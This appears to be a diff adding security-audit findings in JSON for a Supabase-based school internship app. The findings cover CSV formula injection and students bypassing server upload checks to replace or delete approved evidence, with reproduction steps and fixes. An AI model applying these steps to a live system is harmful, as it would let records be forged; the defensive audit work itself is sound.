+      "strategy": "Centralize CSV cell escaping and prefix any leading =, +, -, @, tab, or carriage return with an apostrophe in every export. Add a regression test with formula-leading journal fields.",
+      "code_changes": [
+        {
+          "file_name": "app/api/guru/jurnal/[id]/export/route.ts",
+          "fixed_code": "Use the same formula guard as app/api/admin/laporan/export/route.ts (prefix a single quote for /^[=+\\-@\\t\\r]/) and reuse a shared csvCell helper."
+        }
+      ]
+    },
+    "severity": {
+      "likelihood": {
+        "score": "medium",
+        "reason": "Requires a guru to open the downloaded CSV; the student can place the payload without special access."
+      },
+      "impact": {
+        "score": "medium",
+        "reason": "Spreadsheet formula execution can exfiltrate sheet data or trigger external links in the teacher's environment."
+      },
+      "overall_severity": "medium"
+    },
+    "confidence": {
+      "score": "high",
+      "reason": "The input-to-export path and the missing guard are explicit; the existing admin guard confirms the intended fix."
+    }
+  },
+  {
+    "verdict": "confirmed",
+    "fingerprint": "UPLOAD-EVIDENCE-001",
+    "title": "Students can bypass upload actions and replace or delete approved evidence through direct Storage/PostgREST grants",
+    "description": "The browser Supabase client exposes the public anon key and the student's session. Direct Storage/PostgREST writes are governed by RLS and storage policies that only check folder membership, not the Server Action validation. Any application member can overwrite any document object in the application folder, not only their own upload; a student can also insert a document row with arbitrary file_path/mime_type/ukuran, replace a verified journal photo, or delete it. Admin approval checks only the row's jenis and status and never re-downloads or revalidates the storage object, so the bytes validated at upload and the bytes later shown as approved evidence can differ. The verified DB status and path remain unchanged, so admins/mentors who later open the signed URL see the modified evidence. This defeats the server's magic-byte/exact-size checks and evidence immutability.",
+    "root_cause": "The database and Storage policies expose broad insert/update/delete rights to application members/owners without status, path, MIME, size, or immutable-after-approval constraints; the secure Server Actions are not the only write path.",
+    "intended_behavior": "Only server-validated uploads may create evidence, and approved/verified objects must be immutable to students. Direct database/storage writes must enforce the same path, type, size, status, and ownership rules.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": "lib/supabase/client.ts",
+        "line": 8,
+        "scope": "browser Supabase client with public anon key",
+        "description": "Authenticated students can call Storage and PostgREST directly."
+      },
+      {
+        "kind": "propagation",
+        "file": "supabase/migrations/20261117090100_rls.sql",
+        "line": 390,
+        "scope": "dokumen column grants and insert policy",
+        "description": "Members may insert arbitrary file_path, mime_type, ukuran, and jenis values through the column grant."
+      },
+      {
+        "kind": "propagation",
+        "file": "supabase/migrations/20261117090200_storage.sql",
+        "line": 67,
+        "scope": "storage_dokumen_insert/update",
+        "description": "Any application member can insert or update objects under the application folder."
+      },
+      {
+        "kind": "sink",
+        "file": "lib/data/admin-pengajuan.ts",
+        "line": 365,
+        "scope": "service-role signed URL for admin review",
+        "description": "The admin UI later signs and displays the same path, so replaced content is presented as approved evidence."
+      }
+    ],
+    "evidence": [
+      {
+        "file": "lib/actions/pengajuan.ts",
+        "line": 841,
+        "description": "The secure document action enforces path prefix, storage listing, byte signature, and exact size, but direct PostgREST insert bypasses it."
+      },
+      {
+        "file": "supabase/migrations/20261117090200_storage.sql",
+        "line": 76,
+        "description": "storage_dokumen_update allows any member to update any object in the application folder with no status check."
+      },
+      {
+        "file": "supabase/migrations/20261117090200_storage.sql",
+        "line": 116,
+        "description": "storage_jurnal_update and delete remain available after journal verification; the DB row keeps its verified status."
+      },
+      {
+        "file": "supabase/migrations/20261117090200_storage.sql",
+        "line": 12,
+        "description": "Bucket creation omits allowed_mime_types and file_size_limit."
+      },
+      {
+        "file": "lib/validators/jurnal.ts",
+        "line": 91,
+        "description": "Journal upload trusts client-supplied foto_mime/foto_ukuran and never re-downloads the object."
+      },
+      {
+        "file": "lib/actions/admin-pengajuan.ts",
+        "line": 117,
+        "description": "Document approval checks jenis and status only; it never reads Storage, rechecks magic bytes/size, or compares a hash."
+      }
+    ],
+    "conditions": [
+      {
+        "kind": "authorization_role",
+        "description": "The attacker is an authenticated student/application member."
+      },
+      {
+        "kind": "data_state",
+        "description": "For replacement, the target document or journal has already been approved or verified."
+      },
+      {
+        "kind": "network_routing",
+        "description": "The attacker uses direct Supabase Storage/PostgREST rather than the validated Server Actions."
+      }
+    ],
+    "execution": {
+      "attacker_perspective": "An authenticated student using the public anon key and their own JWT.",
+      "payloads": [
+        "dokumen/<pengajuan-id>/izin-ortu-<uuid>.pdf with different bytes",
+        "jurnal/<siswa-id>/<date>-<uuid>.jpg replacement after verification"
+      ],
+      "instructions": [
+        "In a disposable project, create a dummy application with an approved document and a verified journal.",
+        "Upload a valid dummy file through the normal action, approve it as the dummy admin, then use the dummy student's JWT to update the same Storage path with different bytes; request the same signed path as the admin.",
+        "Separately insert a dummy dokumen row via PostgREST with an expected jenis and arbitrary file_path/mime_type, then observe that admin approval does not revalidate the object.",
+        "Observe that the storage object/row changes while the verified status remains; do not use real evidence."
+      ],
+      "observed_result": "Source trace shows direct member insert/update/delete policies and broad column grants bypass the server-side checks. No live bucket was modified."
+    },
+    "remediation": {
+      "strategy": "Revoke direct insert/update/delete grants for evidence tables and Storage paths from authenticated users. Move uploads to server actions/RPCs that validate path, MIME, signature, size, and state. Make approved objects immutable and versioned, add bucket MIME/size limits, and lock storage writes after verification.",
+      "code_changes": [
+        {
+          "file_name": "supabase/migrations/20261117090200_storage.sql",
+          "fixed_code": "Restrict storage_dokumen_insert/update and storage_jurnal_insert/update/delete by the matching DB row status and uploader/owner; make approved/verified paths immutable; set allowed_mime_types and file_size_limit on the buckets."
+        },
+        {
+          "file_name": "lib/actions/admin-pengajuan.ts",
+          "fixed_code": "Re-download the object at approval and verify its size, magic bytes, and stored hash against the registered metadata before updating the document status."
+        },
+        {
+          "file_name": "lib/actions/jurnal.ts",
+          "fixed_code": "Call validateStoredFile on the uploaded journal object, compare Storage metadata to the claimed MIME, and store a content hash; reject replacements after verification."
+        }
+      ]
+    },
+    "severity": {
+      "likelihood": {
+        "score": "high",
+        "reason": "The public key and user session are sufficient; no special UI or admin action is needed."
+      },
+      "impact": {
+        "score": "high",
+        "reason": "Official parental-consent, company-reply, and journal evidence can be forged, replaced, or deleted after approval."
+      },
+      "overall_severity": "high"
+    },
+    "confidence": {
+      "score": "high",
+      "reason": "The grants, policies, and server bypass are explicit; observed content-type execution is secondary and does not affect the evidence-tampering result."
+    }
+  }
+]
